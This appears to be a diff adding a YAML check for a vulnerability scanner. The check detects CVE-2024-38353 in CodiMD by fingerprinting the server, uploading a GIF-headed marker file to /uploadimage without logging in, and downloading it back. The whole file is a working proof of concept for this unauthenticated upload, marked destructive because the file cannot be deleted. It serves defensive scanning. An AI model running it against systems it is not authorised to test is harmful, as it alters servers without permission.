@@ -1,0 +1,124 @@
+# CVE-2024-38353 - active proof. CodiMD's /uploadimage asks for no login and checks only the image magic number, so a text
+# file starting with GIF89a is stored. Reproduced on the official 2.5.3 and 2.6.1 images. Destructive: the uploaded file
+# stays on the server, CodiMD has no way to delete it.
+uid: 5d1f0c8a-6b2e-4f57-9a43-2c7e8b1d9f04
+name: "CodiMD anonymous image upload and download (CVE-2024-38353)"
+description: |
+  CodiMD stores files sent to /uploadimage and serves them back without any account.
+  The test confirms the server is CodiMD from its CodiMD-Version header (web root, then /codimd), uploads a few bytes that
+  start like a GIF image and hold a random marker, then downloads the returned file without a session and looks for the
+  marker. The file stays on the server, so the test only runs when destructive tests are allowed.
+category: auth-bypass
+cves: [CVE-2024-38353]
+cvss: 5.3
+severity: medium
+confidence_base: 0.30
+tags: [codimd, hackmd, auth-bypass, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-38353"
+  - "https://github.com/hackmdio/codimd/security/advisories/GHSA-2764-jppc-p2hm"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ mark: "noctis" + rand_hex(12) }
+
+  - id: init-base
+    action: set_var
+    var_name: base
+    var_value: ""
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, headers: {}}
+    loop:
+      var: loc
+      over: ["/", "/codimd/"]
+
+  - id: fetch
+    action: http_request
+    method: GET
+    path: "{{loc}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'base == ""'
+    store_as: page
+
+  - id: detect
+    action: script
+    condition: 'base == ""'
+    store_as: base
+    code: |
+      if type_of(page.headers) == "map" && type_of(page.headers["codimd-version"]) == "string" { loc } else { "" }
+
+  - id: upload
+    action: http_request
+    method: POST
+    path: "{{base}}uploadimage"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "multipart/form-data; boundary=noctisboundary"
+    body: "--noctisboundary\r\nContent-Disposition: form-data; name=\"image\"; filename=\"{{rnd.mark}}.gif\"\r\nContent-Type: image/gif\r\n\r\nGIF89a {{rnd.mark}}\r\n--noctisboundary--\r\n"
+    condition: 'base != ""'
+    loop: {var: once, count: 1}
+    store_as: up
+
+  - id: link
+    action: script
+    condition: 'base != ""'
+    store_as: stored
+    code: |
+      let out = "";
+      if up.status == 200 && type_of(up.body) == "string" {
+        let m = eregmatch("\"link\"[ ]*:[ ]*\"[^\"]*uploads(?:\\\\)?/([A-Za-z0-9_.-]+)\"", up.body);
+        if type_of(m) == "array" && m.len() >= 2 { out = m[1]; }
+      }
+      out
+
+  - id: download
+    action: http_request
+    method: GET
+    path: "{{base}}uploads/{{stored}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'base != "" && stored != ""'
+    store_as: down
+
+  - id: verdict
+    action: script
+    condition: 'base != "" && stored != ""'
+    store_as: hit
+    code: |
+      if down.status == 200 && type_of(down.body) == "string" && down.body.contains("GIF89a " + rnd.mark) {
+        base + "uploads/" + stored + " returned the marker uploaded without a session"
+      } else {
+        ""
+      }
+
+  - id: anonymous-upload
+    action: match
+    source: hit
+    pattern: 'returned the marker'
+    condition: 'base != "" && stored != ""'
+    on_match:
+      finding:
+        title: "CodiMD accepts and serves files without login (CVE-2024-38353)"
+        description: "A file was uploaded through /uploadimage and downloaded again without any session. The test file stays in the upload storage."
+        remediation: "Restrict access to the server or to /uploadimage and /uploads: no CodiMD release up to 2.6.1 asks for a login there. Delete the test file from the upload storage."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "{{hit}}"
+      stop: true
